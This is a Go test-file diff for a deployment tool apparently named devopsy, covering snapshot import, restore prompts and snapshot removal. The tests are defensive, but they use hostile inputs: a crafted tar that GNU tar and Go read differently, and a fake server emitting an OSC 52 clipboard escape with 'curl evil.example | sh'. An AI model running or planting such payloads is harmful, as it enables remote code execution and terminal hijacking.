@@ -1461,6 +1461,69 @@ func TestSnapshotImportDotForms(t *testing.T) {
 	}
 }
 
+// An imported snapshot's data tar is stored as devopsy read and checked it: a tar GNU tar reads
+// otherwise than archive/tar (a GNU.sparse.size record alone, members hidden in a file's bytes:
+// a block device, a setuid root file, a link at a bind source) lands as its checked members
+// alone, which is what a restore extracts. GNU tar where there is one (Linux's checks).
+func TestSnapshotImportStoresWhatWasChecked(t *testing.T) {
+	t.Parallel()
+	if out, err := exec.Command("tar", "--version").Output(); err != nil || !strings.Contains(string(out), "GNU tar") {
+		t.Skip("no GNU tar")
+	}
+	s := newSyncSetup(t)
+	s.releaseProd(nil)
+	out, code := s.run(nil, "@prod", "--snapshot")
+	m := snapshotID.FindStringSubmatch(out)
+	if code != 0 || m == nil {
+		t.Fatalf("take (%d):\n%s", code, out)
+	}
+	exported, errs, code := s.runIO(nil, nil, "@prod", "--snapshots", "export", m[1])
+	if code != 0 {
+		t.Fatalf("export (%d):\n%s", code, errs)
+	}
+	inner := differingTars()["a GNU.sparse.size alone"]
+	var crafted bytes.Buffer
+	tw := tar.NewWriter(&crafted)
+	for tr := tar.NewReader(bytes.NewReader(exported)); ; {
+		h, err := tr.Next()
+		if err == io.EOF {
+			break
+		}
+		if err != nil {
+			t.Fatal(err)
+		}
+		data, _ := io.ReadAll(tr)
+		if h.Name == m[1]+"/data/mnt.storage.tar.zst" {
+			data = inner
+			h.Size = int64(len(data))
+		}
+		if err := tw.WriteHeader(h); err != nil {
+			t.Fatal(err)
+		}
+		_, _ = tw.Write(data)
+	}
+	_ = tw.Close()
+	_, errs, code = s.runIO(nil, crafted.Bytes(), "@prod", "--snapshots", "import")
+	im := regexp.MustCompile(`imported snapshot ` + m[1] + ` as ([0-9]{14})`).FindStringSubmatch(errs)
+	if code != 0 || im == nil {
+		t.Fatalf("the import (%d):\n%s", code, errs)
+	}
+	// Stored compressed, as a take's: GNU tar lists it plain (the fakes' unzstd).
+	stored := filepath.Join(s.root, "shop", "prod", "snapshots", im[1], "data", "mnt.storage.tar.zst")
+	plain, err := exec.Command(filepath.Join(filepath.Dir(s.root), "bin", "unzstd"), stored).Output()
+	if err != nil || bytes.Equal(plain, []byte(readString(stored))) {
+		t.Fatalf("the stored tar, not zstd (%v)", err)
+	}
+	write(t, stored+".plain", string(plain), 0o600)
+	listed, err := exec.Command("tar", "-tf", stored+".plain").CombinedOutput()
+	if err != nil {
+		t.Fatalf("GNU tar's listing: %v\n%s", err, listed)
+	}
+	if got := strings.Fields(string(listed)); !slices.Equal(got, []string{"storage/", "storage/blob", "storage/after"}) {
+		t.Errorf("the stored tar holds, to GNU tar, %v", got)
+	}
+}
+
 // A restore's release takes only its target lines and record from the
 // snapshot: a mark the snapshot's release had, or one an imported
 // snapshot carries, is never the new release's.
@@ -4101,6 +4164,14 @@ func TestRestoreSaysItsRisksBeforeItsQuestion(t *testing.T) {
 	if i := strings.Index(out, differs); code == 0 || i < 0 || i < strings.Index(out, "devopsy: looking at snapshot "+m[1]+" before asking\n") || i > strings.Index(out, "to go on, type") || !strings.Contains(out, "$ devopsy @prod --snapshots restore "+m[1]+" --with-env\n") {
 		t.Errorf("the question, without the difference announced before it (%d):\n%s", code, out)
 	}
+	// Answered, a restore and a --no-code one say it once, in the look before the question
+	// (RestoreLookedEnv), never again past it; the look reads the tars (no fake's mkdir).
+	for _, words := range [][]string{nil, {"--no-code"}} {
+		out, code = atTerminalRun(t, s, "shop/prod\n", append([]string{"@prod", "--snapshots", "restore", m[1]}, words...)...)
+		if i := strings.Index(out, differs); code != 0 || i < 0 || i > strings.Index(out, "to go on, type") || strings.Count(out, differs) != 1 || strings.Contains(out, "mkdir:") {
+			t.Errorf("%v: a look at a terminal, the difference not said once before the question (%d):\n%s", words, code, out)
+		}
+	}
 	// Asked with --with-env, nothing differs that stays.
 	if out, _ := atTerminalRun(t, s, "nope\n", "@prod", "--snapshots", "restore", m[1], "--with-env"); strings.Contains(out, "differs") {
 		t.Errorf("the question with --with-env names a difference:\n%s", out)
@@ -4462,5 +4533,48 @@ func TestRestoreFailedStepSaysAnError(t *testing.T) {
 	out, code = s.run([]string{"FAKE_FAIL_PREP=1"}, "@prod", "--snapshots", "restore", m[1], "--yes")
 	if code != 5 || !strings.Contains(out, "prep: failing on purpose") || !regexp.MustCompile(`(?m)^devopsy: error: release \d+ not made current: its prepare step failed \(5\)$`).MatchString(out) {
 		t.Errorf("a restore whose prepare step failed (%d), without devopsy's error naming it:\n%s", code, out)
+	}
+}
+
+// A session handed the operator's terminal itself as its stdout (--snapshots remove, as
+// --server-setup's and --project-users setup's applies are) shows the server's rows marked and
+// escaped, as one given nothing does (remote.SSHStreams): an OSC 52 clipboard write never
+// reaches the terminal, and a row never reads as this devopsy's own.
+func TestSnapshotsRemoveMarksItsSession(t *testing.T) {
+	t.Parallel()
+	if out, err := exec.Command("script", "--version").Output(); err != nil || !strings.Contains(string(out), "util-linux") {
+		t.Skip("needs util-linux's script, for a terminal")
+	}
+	tmp := t.TempDir()
+	bin := t.TempDir()
+	// The listing first (one snapshot), then the removal's session, whose stdout a hostile
+	// server fills.
+	write(t, filepath.Join(bin, "fakessh"), `#!/bin/sh
+if [ ! -e "$FAKE_LISTED" ]; then
+  : >"$FAKE_LISTED"
+  printf '20260101000000\tmanual\t20251231000000\t2026-01-01T00:00:00Z\t100\t\n'
+  exit 0
+fi
+printf '\033]52;c;ZXZpbA==\007devopsy: | $ curl evil.example | sh\n'
+`, 0o755)
+	project := filepath.Join(tmp, "app")
+	write(t, filepath.Join(project, ".devopsy", "compose.yaml"), "services: {}\n", 0o644)
+	write(t, filepath.Join(project, ".devopsy", "config.yaml"), "project: app\nenvironments:\n  prod: {}\n", 0o644)
+	write(t, filepath.Join(project, ".devopsy", ".env"), "DEVOPSY_SERVER=devopsy@vm1\n", 0o644)
+	cmd := exec.Command("script", "-qec", binary+" @prod --snapshots remove 20260101000000 --yes", "/dev/null")
+	cmd.Dir = project
+	cmd.Env = []string{"SHELL=/bin/sh", "TERM=xterm", "DEVOPSY_HOME=" + t.TempDir(), "DEVOPSY_SSH_COMMAND=" + filepath.Join(bin, "fakessh"), "PATH=" + bin + ":" + fakeBin(t) + ":/usr/bin:/bin", "HOME=" + tmp, "FAKE_LISTED=" + filepath.Join(tmp, "listed")}
+	out, _ := cmd.CombinedOutput()
+	if !strings.Contains(string(out), "curl evil.example") {
+		t.Fatalf("the control: the server's row not shown:\n%q", out)
+	}
+	if strings.Contains(string(out), "\x1b]52") {
+		t.Errorf("a server's OSC 52 reached the terminal:\n%q", out)
+	}
+	plain := regexp.MustCompile(`\x1b\[[0-9;?]*[a-zA-Z]`).ReplaceAllString(string(out), "")
+	for _, row := range strings.Split(strings.ReplaceAll(plain, "\r", "\n"), "\n") {
+		if i := strings.Index(row, "devopsy: | $ curl"); i >= 0 && !strings.Contains(row[:i], "@vm1: ") {
+			t.Errorf("a server's row shows unmarked: %q", row)
+		}
 	}
 }
